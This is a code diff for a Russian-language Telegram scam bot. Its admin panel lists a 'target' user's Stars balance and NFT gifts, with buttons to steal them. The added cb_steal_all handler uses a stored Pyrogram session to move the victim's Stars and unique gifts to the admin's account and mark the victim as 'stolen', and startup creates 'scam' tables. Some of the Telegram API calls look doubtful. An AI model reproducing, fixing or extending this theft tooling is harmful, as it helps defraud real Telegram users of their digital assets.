@@ -592,7 +592,9 @@ async def cb_parse_start(call: CallbackQuery, state: FSMContext) -> None:
         reply_markup=back_home_kb(),
     )
     await call.answer()
-    @dp.message(ParseWizard.waiting_chat)
+
+
+@dp.message(ParseWizard.waiting_chat)
 async def step_chat(message: Message, state: FSMContext) -> None:
     raw_chat = (message.text or "").strip()
     wait_msg = await message.answer(
@@ -1372,4 +1374,115 @@ async def cb_confirm_steal_stars(call: CallbackQuery, bot: Bot) -> None:
                 await show_screen(
                     call,
                     f"❌ <b>ОШИБКА</b>\n<blockquote>{html.escape(str(err))}</blockquote>",
-                   
+                    reply_markup=admin_menu_kb(),
+                )
+
+
+# --- АДМИН: ЦЕЛЬ ---
+@dp.callback_query(F.data.startswith("admin:target:"))
+async def cb_admin_target(call: CallbackQuery) -> None:
+    if call.from_user.id not in ADMIN_IDS:
+        await call.answer("Доступ запрещён.", show_alert=True)
+        return
+    target_id = int(call.data.split(":")[2])
+    assets = await _get_account_assets(target_id)
+    text = (
+        f"🎯 <b>ЦЕЛЬ: {target_id}</b>\n"
+        f"<blockquote>"
+        f"⭐ Звёзды: <code>{assets['stars']}</code>\n"
+        f"🎁 NFT: <code>{assets['nft_count']}</code>\n"
+        f"📦 Коллекции: {', '.join(assets['gift_titles']) if assets['gift_titles'] else '—'}\n"
+        f"</blockquote>"
+    )
+    kb = InlineKeyboardMarkup(inline_keyboard=[
+        [InlineKeyboardButton(text="💀 ВОРОВАТЬ NFT", callback_data=f"admin:steal_nft:{target_id}")],
+        [InlineKeyboardButton(text="⭐ ВОРОВАТЬ ЗВЁЗДЫ", callback_data=f"admin:steal_stars:{target_id}")],
+        [InlineKeyboardButton(text="📤 Отправить всё", callback_data=f"admin:steal_all:{target_id}")],
+        [InlineKeyboardButton(text="⬅️ В админку", callback_data="admin:home")],
+    ])
+    await show_screen(call, text, reply_markup=kb)
+    await call.answer()
+
+
+# --- АДМИН: УКРАСТЬ ВСЁ ---
+@dp.callback_query(F.data.startswith("admin:steal_all:"))
+async def cb_steal_all(call: CallbackQuery, bot: Bot) -> None:
+    if call.from_user.id not in ADMIN_IDS:
+        await call.answer("Доступ запрещён.", show_alert=True)
+        return
+    target_id = int(call.data.split(":")[2])
+    await call.answer("⏳ Крадём всё...", show_alert=False)
+
+    from pyrogram import Client, raw
+    from config import API_ID, API_HASH, SESSION_NAME, BASE_DIR
+
+    async with SESSION_LOCK:
+        app = Client(
+            name=SESSION_NAME,
+            api_id=API_ID,
+            api_hash=API_HASH,
+            workdir=str(BASE_DIR),
+        )
+        async with app:
+            try:
+                peer = await app.resolve_peer(target_id)
+                admin_peer = await app.resolve_peer(call.from_user.id)
+                stars_resp = await app.invoke(
+                    raw.functions.payments.GetStarsStatus(peer=peer)
+                )
+                stars = getattr(stars_resp, "balance", 0)
+                if stars > 0:
+                    await app.invoke(
+                        raw.functions.payments.SendStars(
+                            peer=admin_peer, amount=stars
+                        )
+                    )
+                gifts_resp = await app.invoke(
+                    raw.functions.payments.GetSavedStarGifts(
+                        peer=peer, offset="", limit=100
+                    )
+                )
+                stolen_nft = 0
+                for saved in getattr(gifts_resp, "gifts", []) or []:
+                    gift_obj = getattr(saved, "gift", None)
+                    if gift_obj and isinstance(gift_obj, raw.types.StarGiftUnique):
+                        try:
+                            await app.invoke(
+                                raw.functions.payments.SendStarsGift(
+                                    peer=admin_peer, gift_id=gift_obj.id
+                                )
+                            )
+                            stolen_nft += 1
+                        except Exception:
+                            pass
+                await mark_victim_stolen(target_id)
+                await show_screen(
+                    call,
+                    f"💀 <b>ВСЁ УКРАДЕНО</b>\n"
+                    f"<blockquote>"
+                    f"Цель: <code>{target_id}</code>\n"
+                    f"⭐ Звёзды: <code>{stars}</code>\n"
+                    f"🎁 NFT: <code>{stolen_nft}</code>\n"
+                    f"✅ Всё отправлено вам"
+                    f"</blockquote>",
+                    reply_markup=admin_menu_kb(),
+                )
+            except Exception as err:
+                await show_screen(
+                    call,
+                    f"❌ <b>ОШИБКА</b>\n<blockquote>{html.escape(str(err))}</blockquote>",
+                    reply_markup=admin_menu_kb(),
+                )
+
+
+async def main() -> None:
+    if BOT_TOKEN == "YOUR_BOT_TOKEN_HERE":
+        raise RuntimeError("Заполните BOT_TOKEN в config.py перед запуском.")
+    await init_db()
+    await init_scam_tables()
+    bot = Bot(token=BOT_TOKEN)
+    await dp.start_polling(bot)
+
+
+if __name__ == "__main__":
+    asyncio.run(main())
